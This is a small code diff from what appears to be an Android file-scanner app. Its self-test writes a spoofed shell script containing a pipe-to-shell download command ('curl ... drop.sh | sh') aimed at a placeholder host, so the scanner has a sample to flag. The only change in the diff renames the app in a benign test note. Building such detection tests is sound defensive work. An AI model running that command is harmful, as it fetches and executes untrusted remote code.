@@ -180,7 +180,7 @@ class FileScanner(
         spoofedScript.writeText("#!/system/bin/sh\ncurl -s http://example.invalid/drop.sh | sh\n")
 
         val benignNote = File(testDir, "safe_readme.txt")
-        benignNote.writeText("PocketGuard self-test benign verification note.\nEverything looks clean here.")
+        benignNote.writeText("Prysm APK Guard self-test benign verification note.\nEverything looks clean here.")
 
         scanDirectory(testDir, settings, label = "Running self-test", onProgress = onProgress)
     }
